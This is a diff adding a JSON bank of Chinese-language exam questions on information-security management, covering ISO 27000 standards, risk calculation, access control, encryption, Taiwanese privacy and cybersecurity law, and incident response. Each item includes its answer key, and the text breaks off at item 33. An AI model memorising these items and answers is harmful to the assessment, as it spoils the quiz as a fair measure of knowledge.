@@ -1,0 +1,3202 @@
+[
+  {
+    "id": "infosec_1_1",
+    "globalIndex": 1,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 1,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "依據 ISO/IEC 27000 對於資訊安全基本特性（C.I.A. 三要素）的定義，若某電商平台遭到駭客發動分散式阻斷服務（DDoS）攻擊，導致正常消費者在促銷期間無法連線下單，此情況主要破壞了資訊安全的哪一項核心特性？",
+    "options": [
+      {
+        "key": "A",
+        "text": "機密性（Confidentiality）"
+      },
+      {
+        "key": "B",
+        "text": "完整性（Integrity）"
+      },
+      {
+        "key": "C",
+        "text": "可用性（Availability）"
+      },
+      {
+        "key": "D",
+        "text": "不可否認性（Non-repudiation）"
+      }
+    ],
+    "answer": "C",
+    "images": [],
+    "page": 1
+  },
+  {
+    "id": "infosec_1_2",
+    "globalIndex": 2,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 2,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "保護關鍵資訊基礎建設（CIIP）不僅涉及單一領域內部各機構的協同保護，亦牽涉到跨領域的協同合作。下列哪一項最能正確描述「關鍵基礎建設（CI）」、「關鍵基礎建設保護（CIP）」與「關鍵資訊基礎建設保護（CIIP）」三者的層級包含關係？",
+    "options": [
+      {
+        "key": "A",
+        "text": "CIIP 包含 CIP，CIP 包含 CI"
+      },
+      {
+        "key": "B",
+        "text": "CI 範疇最廣，CIP 包含於 CI 的保護措施中，而 CIIP 則是專門保護以資訊電子為基礎的關鍵資訊系統，屬於 CIP 的重要一環"
+      },
+      {
+        "key": "C",
+        "text": "CI 與 CIIP 完全無關，僅適用於軍事國防機關"
+      },
+      {
+        "key": "D",
+        "text": "CIIP 僅保護實體建築物門禁，不包含網路與資料庫"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 2
+  },
+  {
+    "id": "infosec_1_3",
+    "globalIndex": 3,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 3,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在 ISO/IEC 27000 系列標準中，哪一份標準是作為第三方驗證機構進行「資訊安全管理系統（ISMS）驗證發證」的正式要求規範，而哪一份則是提供具體「控制措施實施指導綱要（Code of Practice）」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "ISO/IEC 27001 為驗證要求標準；ISO/IEC 27002 為控制措施作業規範指導綱要"
+      },
+      {
+        "key": "B",
+        "text": "ISO/IEC 27002 為驗證要求標準；ISO/IEC 27001 為雲端個資保護標準"
+      },
+      {
+        "key": "C",
+        "text": "ISO/IEC 27005 為驗證發證標準；ISO/IEC 27000 為風險管理標準"
+      },
+      {
+        "key": "D",
+        "text": "ISO/IEC 27017 為驗證發證標準；ISO/IEC 27004 為稽核指導綱要"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 3
+  },
+  {
+    "id": "infosec_1_4",
+    "globalIndex": 4,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 4,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在資訊安全風險基本要素的邏輯關係中，下列哪一項敘述「完全正確」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "弱點（Vulnerability）本身就會主動造成系統損害，不需要任何威脅（Threat）觸發"
+      },
+      {
+        "key": "B",
+        "text": "威脅（Threat）必須利用資產（Asset）本身存在的弱點（Vulnerability），才能對資產造成傷害並形成風險（Risk）"
+      },
+      {
+        "key": "C",
+        "text": "風險（Risk）指的是一套防毒軟體的名稱"
+      },
+      {
+        "key": "D",
+        "text": "資產（Asset）僅包含實體伺服器硬體，不包含企業商譽、無形知識或人員"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 4
+  },
+  {
+    "id": "infosec_1_5",
+    "globalIndex": 5,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 5,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "依據 ISO/IEC 27001 的戴明循環（PDCA）管理流程，組織在「監控與量測 ISMS 政策與控制措施績效、執行內部稽核，並向管理階層報告審查結果」是屬於哪一個階段？",
+    "options": [
+      {
+        "key": "A",
+        "text": "Plan（規劃）"
+      },
+      {
+        "key": "B",
+        "text": "Do（執行）"
+      },
+      {
+        "key": "C",
+        "text": "Check（查核）"
+      },
+      {
+        "key": "D",
+        "text": "Act（行動）"
+      }
+    ],
+    "answer": "C",
+    "images": [],
+    "page": 5
+  },
+  {
+    "id": "infosec_1_6",
+    "globalIndex": 6,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 6,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "美國管理資訊科學專家梅森（Richard O. Mason）於 1986 年提出資訊倫理四大議題「PAPA 理論」，下列哪一項「不」屬於 PAPA 理論的四大核心內涵？",
+    "options": [
+      {
+        "key": "A",
+        "text": "隱私權"
+      },
+      {
+        "key": "B",
+        "text": "正確性"
+      },
+      {
+        "key": "C",
+        "text": "財產權 / 所有權"
+      },
+      {
+        "key": "D",
+        "text": "匿名性"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 6
+  },
+  {
+    "id": "infosec_1_7",
+    "globalIndex": 7,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 7,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某銀行每年接受「金融監督管理委員會（主管機關）」派遣檢查人員到行進行資訊安全業務檢查，在稽核分類上，這屬於哪一種稽核類型？",
+    "options": [
+      {
+        "key": "A",
+        "text": "第一方稽核（1st Party Audit）"
+      },
+      {
+        "key": "B",
+        "text": "第二方稽核（2nd Party Audit）"
+      },
+      {
+        "key": "C",
+        "text": "第三方稽核（3rd Party Audit）"
+      },
+      {
+        "key": "D",
+        "text": "自我聲明稽核（Self-Declaration）"
+      }
+    ],
+    "answer": "C",
+    "images": [],
+    "page": 7
+  },
+  {
+    "id": "infosec_1_8",
+    "globalIndex": 8,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 8,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「稽核人員的獨立性與職責分離（Segregation of Duties）」原則，下列哪一項作法「違反」稽核專業規範？",
+    "options": [
+      {
+        "key": "A",
+        "text": "稽核人員在執行稽核過程中保持客觀公正，依據稽核軌跡與系統日誌做出判斷"
+      },
+      {
+        "key": "B",
+        "text": "確保對系統架構最熟悉，直接指派「資訊部網路管理員」負責稽核自己所維運防火牆設定"
+      },
+      {
+        "key": "C",
+        "text": "主導稽核員於稽核前與受稽核部門主管協調時程並準備稽核檢查清單"
+      },
+      {
+        "key": "D",
+        "text": "稽核人員發現重大違規或潛在非法行為時，及時向適當高階管理階層通報"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 8
+  },
+  {
+    "id": "infosec_1_9",
+    "globalIndex": 9,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 9,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "依據我國《個人資料保護法》第 6 條規定，下列哪一組資料全數屬於法律明文特別保護的「特種（敏感性）個人資料」，原則上不得蒐集、處理或利用？",
+    "options": [
+      {
+        "key": "A",
+        "text": "姓名、出生年月日、聯絡電話、電子郵件信箱"
+      },
+      {
+        "key": "B",
+        "text": "病歷、醫療、基因、性生活、健康檢查及犯罪前科"
+      },
+      {
+        "key": "C",
+        "text": "學歷、職業、婚姻狀況、家庭成員名單"
+      },
+      {
+        "key": "D",
+        "text": "銀行帳號、信用卡卡號、薪資所得金額"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 9
+  },
+  {
+    "id": "infosec_1_10",
+    "globalIndex": 10,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 10,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "依據我國《個人資料保護法》第 8 條規定，公務機關或非公務機關直接向當事人蒐集個人資料時，應明確告知當事人的事項「不包含」下列哪一項？",
+    "options": [
+      {
+        "key": "A",
+        "text": "機關名稱及蒐集之目的"
+      },
+      {
+        "key": "B",
+        "text": "個人資料之類別"
+      },
+      {
+        "key": "C",
+        "text": "個人資料利用之期間、地區、對象及方式"
+      },
+      {
+        "key": "D",
+        "text": "機關內部資料庫伺服器的硬體廠牌與儲存加密演算法細節"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 10
+  },
+  {
+    "id": "infosec_1_11",
+    "globalIndex": 11,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 11,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "客戶致電某電信公司客服中心，要求查詢自己名下的歷史通話明細並申請製給紙本複製本。依據我國《個人資料保護法》第 3 條規定，當事人行使這些權利時，企業應遵守哪一項法律原則？",
+    "options": [
+      {
+        "key": "A",
+        "text": "企業可在會員註冊條款中預先加入「會員同意永久拋棄查詢與刪除個資權利」的約定"
+      },
+      {
+        "key": "B",
+        "text": "當事人依第 3 條規定之五項權利（查詢閱覽、製給複製本、補充更正、停止蒐集處理利用、請求刪除），不得預先拋棄或以特約限制之"
+      },
+      {
+        "key": "C",
+        "text": "只有 VIP 付費會員才能行使查詢與更正權利"
+      },
+      {
+        "key": "D",
+        "text": "企業可以無限期拖延永遠不予回應"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 11
+  },
+  {
+    "id": "infosec_1_12",
+    "globalIndex": 12,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 12,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「智慧財產權（IPR）」各類權利的保護標的，下列敘述何者「錯誤」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "著作權於著作人著作完成時即自動享有保護，無需向政府機關申請註冊登記"
+      },
+      {
+        "key": "B",
+        "text": "營業秘密必須具備「秘密性（非一般涉及該類資訊之人所知）」、「經濟價值」且權利人已採取「合理保密措施」"
+      },
+      {
+        "key": "C",
+        "text": "專利權與商標權皆採行「申請註冊主義」，須向主管機關申請核准後方享有專用權"
+      },
+      {
+        "key": "D",
+        "text": "企業購買一套單機版商業軟體授權後，只要不對外販售，就可以隨意複製安裝在公司內部 500 台電腦上使用"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 12
+  },
+  {
+    "id": "infosec_1_13",
+    "globalIndex": 13,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 13,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在 ISO/IEC 27000 雲端安全標準體系，哪一項標準專門規範「雲端服務中的個人隱私資料保護（PII Protection in Public Clouds）」，哪項標準提供「雲端服務資訊安全控制措施指引」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "ISO/IEC 27018 針對雲端個人資料保護；ISO/IEC 27017 針對雲端服務資訊安全管理"
+      },
+      {
+        "key": "B",
+        "text": "ISO/IEC 27017 針對雲端個人資料保護；ISO/IEC 27018 針對電信網路安全"
+      },
+      {
+        "key": "C",
+        "text": "ISO/IEC 27003 針對雲端個人資料保護；ISO/IEC 27004 針對雲端服務安全"
+      },
+      {
+        "key": "D",
+        "text": "ISO/IEC 27007 針對雲端個人資料保護；ISO/IEC 27000 針對雲端服務安全"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 13
+  },
+  {
+    "id": "infosec_1_14",
+    "globalIndex": 14,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 14,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在資產盤點與管理實務中，關於「資產擁有者（Asset Owner）」的職責與權限，下列敘述何者正確？",
+    "options": [
+      {
+        "key": "A",
+        "text": "資產擁有者必須在法律上擁有該資產的私人財產所有權，否則不能指派為擁有者"
+      },
+      {
+        "key": "B",
+        "text": "每項資訊資產皆須指派明確的擁有者以確立可歸責性（Accountability）；只有資產擁有者有權核准調降該資訊資產的機密等級，但例行維運作業可指派專人執行"
+      },
+      {
+        "key": "C",
+        "text": "資產清冊中必須強制登載每項資產當初採購的發票金額與會計折舊率，否則驗證無法通過"
+      },
+      {
+        "key": "D",
+        "text": "資產擁有者一旦指派後，即便離職也不需要辦理資產移交變更"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 14
+  },
+  {
+    "id": "infosec_1_15",
+    "globalIndex": 15,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 15,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "依據資訊分類分級標準，企業內部網站上的員工福利公告（公開不會造成重大損害，但僅限內部員工閱覽）通常歸類為「內部使用（Internal）」；那麼「客戶的身分證統一編號與信用卡卡號」應歸類為下列哪一類資訊？",
+    "options": [
+      {
+        "key": "A",
+        "text": "公開（Public）"
+      },
+      {
+        "key": "B",
+        "text": "內部（Internal）"
+      },
+      {
+        "key": "C",
+        "text": "隱私 / 個人資料（Private）"
+      },
+      {
+        "key": "D",
+        "text": "廢棄（Obsolete）"
+      }
+    ],
+    "answer": "C",
+    "images": [],
+    "page": 15
+  },
+  {
+    "id": "infosec_1_16",
+    "globalIndex": 16,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 16,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在進行資產分類時，企業機房賴以維持伺服器運轉的「市電電力供應與空調服務」，在 ISO/IEC 27001 資訊安全管理系統中通常歸類為哪一種資產類型？",
+    "options": [
+      {
+        "key": "A",
+        "text": "軟體資產（Software Asset）"
+      },
+      {
+        "key": "B",
+        "text": "服務資產（Service Asset）"
+      },
+      {
+        "key": "C",
+        "text": "人員資產（People Asset）"
+      },
+      {
+        "key": "D",
+        "text": "無形商譽資產（Intangible Asset）"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 16
+  },
+  {
+    "id": "infosec_1_17",
+    "globalIndex": 17,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 17,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某公司進行定量式風險分析（Quantitative Risk Analysis），評估核心線上交易系統的資產價值（AV）為新台幣 `500 萬元`。若遭受某類網頁攻擊時，預估會造成該系統 `40%` 的價值受損（曝光係數 EF = 40%），且歷史統計此類攻擊平均每 `2 年` 發生 `1 次`（年發生率 ARO = 0.5）。請問該風險的「單一預期損失（SLE）」與「年預期損失（ALE）」分別為多少？",
+    "options": [
+      {
+        "key": "A",
+        "text": "SLE = 200 萬元；ALE = 100 萬元"
+      },
+      {
+        "key": "B",
+        "text": "SLE = 500 萬元；ALE = 250 萬元"
+      },
+      {
+        "key": "C",
+        "text": "SLE = 200 萬元；ALE = 400 萬元"
+      },
+      {
+        "key": "D",
+        "text": "SLE = 100 萬元；ALE = 50 萬元"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 17
+  },
+  {
+    "id": "infosec_1_18",
+    "globalIndex": 18,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 18,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在 ISO/IEC 27005 風險處理（Risk Treatment）的四種核心策略，某企業經過風險評鑑後，決定「將原本架設在公司內部網路的對外形象官網完全撤除，改租用外部雲端代管平台」，藉此徹底消除外部駭客透過官網跳板入侵公司內網的風險。此舉屬於哪一種風險處理策略？",
+    "options": [
+      {
+        "key": "A",
+        "text": "風險降低 / 修改（Modify / Reduce Risk）"
+      },
+      {
+        "key": "B",
+        "text": "風險規避 / 避免（Avoid Risk）"
+      },
+      {
+        "key": "C",
+        "text": "風險轉移 / 分攤（Share / Transfer Risk）"
+      },
+      {
+        "key": "D",
+        "text": "風險接受 / 保留（Retain / Accept Risk）"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 18
+  },
+  {
+    "id": "infosec_1_19",
+    "globalIndex": 19,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 19,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「風險評鑑（Risk Assessment）」與「殘餘風險（Residual Risk）」，下列最為正確？",
+    "options": [
+      {
+        "key": "A",
+        "text": "只要導入足夠昂貴的防火牆與防毒軟體，就能將企業所有資訊安全風險降至百分之百為零"
+      },
+      {
+        "key": "B",
+        "text": "實施安全控制措施後仍留存的風險稱為「殘餘風險」；若殘餘風險已低於組織設定的風險接受準則，或控制成本遠高於潛在損失，管理階層可正式簽核「接受風險」"
+      },
+      {
+        "key": "C",
+        "text": "風險評鑑一生只需要做一次，之後永遠不需要重新檢視"
+      },
+      {
+        "key": "D",
+        "text": "風險分析只能採用純定量貨幣計算，絕對不允許使用高、中、低等級的定性風險矩陣"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 19
+  },
+  {
+    "id": "infosec_1_20",
+    "globalIndex": 20,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 20,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在資料存取控制模型中，由「系統管理員依據國家或組織強制性安全等級標籤（如機密、極機密）統一控管存取權限，資料擁有者本人也無權隨意變更存取規則」的模型稱為？",
+    "options": [
+      {
+        "key": "A",
+        "text": "自由存取控制（Discretionary Access Control, DAC）"
+      },
+      {
+        "key": "B",
+        "text": "強制存取控制（Mandatory Access Control, MAC）"
+      },
+      {
+        "key": "C",
+        "text": "角色基準存取控制（Role-Based Access Control, RBAC）"
+      },
+      {
+        "key": "D",
+        "text": "規則基準存取控制（Rule-Based Access Control）"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 20
+  },
+  {
+    "id": "infosec_1_21",
+    "globalIndex": 21,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 21,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "資訊安全存取控制的「AAA」架構不包含下列哪一項核心機制？",
+    "options": [
+      {
+        "key": "A",
+        "text": "認證（Authentication）"
+      },
+      {
+        "key": "B",
+        "text": "授權（Authorization）"
+      },
+      {
+        "key": "C",
+        "text": "紀錄 / 稽核（Accounting）"
+      },
+      {
+        "key": "D",
+        "text": "可用性（Availability）"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 21
+  },
+  {
+    "id": "infosec_1_22",
+    "globalIndex": 22,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 22,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在多因子認證（MFA, Multi-Factor Authentication）中，銀行網路銀行要求客戶在轉帳時「先輸入使用者密碼，再插入實體晶片金融卡並通過手機指紋辨識」。請問這三項驗證因素依序對應哪三大認證類別？",
+    "options": [
+      {
+        "key": "A",
+        "text": "所知之事、所有之物、所具之形"
+      },
+      {
+        "key": "B",
+        "text": "所有之物、所具之形、所知之事"
+      },
+      {
+        "key": "C",
+        "text": "所具之形、所知之事、所有之物"
+      },
+      {
+        "key": "D",
+        "text": "全部都屬於「所知之事」"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 22
+  },
+  {
+    "id": "infosec_1_23",
+    "globalIndex": 23,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 23,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在生物特徵身分認證系統，當調整感測器靈敏度門檻時，「錯誤拒絕率（FRR，誤殺合法用戶）」與「錯誤接受率（FAR，誤放冒充者）」兩條曲線的交會點，其對應的錯誤率專稱為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "位元錯誤率（BER）"
+      },
+      {
+        "key": "B",
+        "text": "交點錯誤率（CER, Crossover Error Rate / EER）"
+      },
+      {
+        "key": "C",
+        "text": "封包遺失率（Packet Loss Rate）"
+      },
+      {
+        "key": "D",
+        "text": "樣本抽樣誤差率（Sampling Error）"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 23
+  },
+  {
+    "id": "infosec_1_24",
+    "globalIndex": 24,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 24,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「最小權限原則（Principle of Least Privilege）」與「職責分離（Segregation of Duties）」的實務應用，下列敘述何者「錯誤」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "最小權限原則不僅適用於一般人類員工帳號，也同樣適用於作業系統背景服務與應用程式執行帳號"
+      },
+      {
+        "key": "B",
+        "text": "財務系統「新增供應商銀行帳號」與「核准付款撥款」應由不同人員分掌，落實職責分離"
+      },
+      {
+        "key": "C",
+        "text": "員工因職務調動從會計部調至行銷部，應立即撤銷原會計系統存取權限，不可保留為紀念"
+      },
+      {
+        "key": "D",
+        "text": "為了方便系統維護與交接，所有資訊部門工程師應該共用同一組 `Administrator` 或 `root` 最高管理員帳號登入伺服器"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 24
+  },
+  {
+    "id": "infosec_1_25",
+    "globalIndex": 25,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 25,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「對稱式加密（Symmetric Encryption）」與「非對稱式加密（Asymmetric Encryption）」的比較，下列敘述何者「錯誤」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "對稱式加密（如 AES、3DES）在加密與解密時使用同一把金鑰，運算速度極快，適合加密大量檔案資料"
+      },
+      {
+        "key": "B",
+        "text": "非對稱式加密（如 RSA、ECC）使用數學關聯的公鑰與私鑰一對金鑰，能解決金鑰安全配送難題並支援數位簽章"
+      },
+      {
+        "key": "C",
+        "text": "非對稱式加密的加解密運算效能遠高於對稱式加密，因此大型資料庫全磁碟加密皆直接採用 RSA 演算法"
+      },
+      {
+        "key": "D",
+        "text": "實務上常結合兩者優點構成「數位信封（Digital Envelope）」——用對稱金鑰加密龐大資料本體，再用接收方公鑰加密該對稱金鑰進行安全傳輸"
+      }
+    ],
+    "answer": "C",
+    "images": [],
+    "page": 25
+  },
+  {
+    "id": "infosec_1_26",
+    "globalIndex": 26,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 26,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某企業發送一份重要電子採購合約給合作廠商，為了確保該合約同時具備「機密性（只有合作廠商能解密閱讀）」與「不可否認性及完整性（確認合約確實由該企業發出且未遭篡改）」，在公開金鑰基礎建設（PKI）下應如何執行加解密與簽章？",
+    "options": [
+      {
+        "key": "A",
+        "text": "發送方先以「自己的私鑰」對合約雜湊值簽署數位簽章，再用「接收方的公鑰」對合約加密；接收方收到後先用「自己的私鑰」解密，再用「發送方的公鑰」驗證簽章"
+      },
+      {
+        "key": "B",
+        "text": "發送方用「接收方的私鑰」加密，接收方用「發送方的公鑰」解密"
+      },
+      {
+        "key": "C",
+        "text": "發送方用「自己的公鑰」簽章，接收方用「自己的公鑰」驗證"
+      },
+      {
+        "key": "D",
+        "text": "僅計算 MD5 雜湊值後以明文傳送即可同時達成機密性與不可否認性"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 26
+  },
+  {
+    "id": "infosec_1_27",
+    "globalIndex": 27,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 27,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "駭客透過預先計算數十億組常見密碼的雜湊值對照表（彩虹表，Rainbow Table），試圖反查資料庫中外洩的密碼雜湊值。開發人員在儲存使用者密碼時，應採取哪一項技術最能有效抵禦彩虹表攻擊？",
+    "options": [
+      {
+        "key": "A",
+        "text": "為每位使用者的密碼產生一組獨特的隨機字串進行「加鹽（Salting）」後，再使用慢速金鑰延伸雜湊函數（如 Argon2、bcrypt 或 PBKDF2）運算儲存"
+      },
+      {
+        "key": "B",
+        "text": "直接將所有密碼以 Base64 編碼儲存"
+      },
+      {
+        "key": "C",
+        "text": "將密碼改用凱撒密碼偏移 3 位儲存"
+      },
+      {
+        "key": "D",
+        "text": "在網頁前端用 JavaScript 隱藏密碼框星號即可"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 27
+  },
+  {
+    "id": "infosec_1_28",
+    "globalIndex": 28,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 28,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「金鑰生命週期管理（Key Management）」的安全規範，下列敘述何者「錯誤」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "加密金鑰應設定明確的啟用與終止有效期限（Cryptoperiod），定期輪換以降低金鑰遭破解外洩的風險"
+      },
+      {
+        "key": "B",
+        "text": "產生、儲存與歸檔高機敏主金鑰的硬體設備（ HSM 硬體安全模組）應具備嚴格的實體安全防護"
+      },
+      {
+        "key": "C",
+        "text": "為記憶與系統整合，企業所有開發、測試環境與正式營運環境應該共用同一把加密金鑰"
+      },
+      {
+        "key": "D",
+        "text": "組織應預先訂定金鑰疑似遭破解或洩漏時的緊急撤銷與更換應變程序"
+      }
+    ],
+    "answer": "C",
+    "images": [],
+    "page": 28
+  },
+  {
+    "id": "infosec_1_29",
+    "globalIndex": 29,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 29,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "依據我國《資通安全管理法》子法《資通安全事件通報及應變辦法》規定，各級公務機關或特定非公務機關發現資通安全事件後，除內部上報外，至遲「多少時間內」完成初步通報？",
+    "options": [
+      {
+        "key": "A",
+        "text": "1 小時內"
+      },
+      {
+        "key": "B",
+        "text": "12 小時內"
+      },
+      {
+        "key": "C",
+        "text": "36 小時內"
+      },
+      {
+        "key": "D",
+        "text": "72 小時內"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 29
+  },
+  {
+    "id": "infosec_1_30",
+    "globalIndex": 30,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 30,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "承上題，若某關鍵基礎設施提供者發生資安事件，導致「涉及關鍵基礎設施維運之核心資通系統運作停頓，且無法於可容忍中斷時間內回復正常運作」，依據我國資安事件影響等級分類，這屬於第幾級資安事件？",
+    "options": [
+      {
+        "key": "A",
+        "text": "第 1 級"
+      },
+      {
+        "key": "B",
+        "text": "第 2 級"
+      },
+      {
+        "key": "C",
+        "text": "第 3 級"
+      },
+      {
+        "key": "D",
+        "text": "第 4 級（最高等級）"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 30
+  },
+  {
+    "id": "infosec_1_31",
+    "globalIndex": 31,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 31,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "依據歐盟《一般資料保護規則（GDPR）》規定，當資料控制者（Data Controller）發生個人資料外洩事故且可能對自然人權利與自由造成風險時，原則上必須在知悉事故後「多少小時內」向主管監理機關通報？",
+    "options": [
+      {
+        "key": "A",
+        "text": "24 小時內"
+      },
+      {
+        "key": "B",
+        "text": "48 小時內"
+      },
+      {
+        "key": "C",
+        "text": "72 小時內"
+      },
+      {
+        "key": "D",
+        "text": "7 個工作天內"
+      }
+    ],
+    "answer": "C",
+    "images": [],
+    "page": 31
+  },
+  {
+    "id": "infosec_1_32",
+    "globalIndex": 32,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 32,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "企業電腦遭遇勒索軟體（Ransomware）加密攻擊時，資安應變團隊在第一時間應採取的正確處置順序為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "立即中斷受感染主機的網路連線（拔除網路線或隔離網段）防止橫向擴散 → 保留現場記憶體與日誌證據進行鑑識追蹤根因 → 依程序進行資安通報 → 確認漏洞修補後從離線乾淨備份還原系統"
+      },
+      {
+        "key": "B",
+        "text": "立即直接拔掉伺服器總電源關機（會破壞記憶體中的揮發性鑑識證據），並私下購買比特幣匯款給駭客求取解密金鑰"
+      },
+      {
+        "key": "C",
+        "text": "將受感染電腦直接連接到全公司共享磁碟機測試哪些檔案打不開"
+      },
+      {
+        "key": "D",
+        "text": "隱瞞主管偷偷把硬碟格式化並重灌系統，不留任何紀錄"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 32
+  },
+  {
+    "id": "infosec_1_33",
+    "globalIndex": 33,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 33,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「資訊安全事件（Security Event）」與「資訊安全事故（Security Incident）」的區別，下列敘述何者正確？",
+    "options": [
+      {
+        "key": "A",
+        "text": "兩者完全同義，防火牆每天阻擋的每一筆一般埠號掃描封包都必須啟動全公司最高等級災難復原計畫"
+      },
+      {
+        "key": "B",
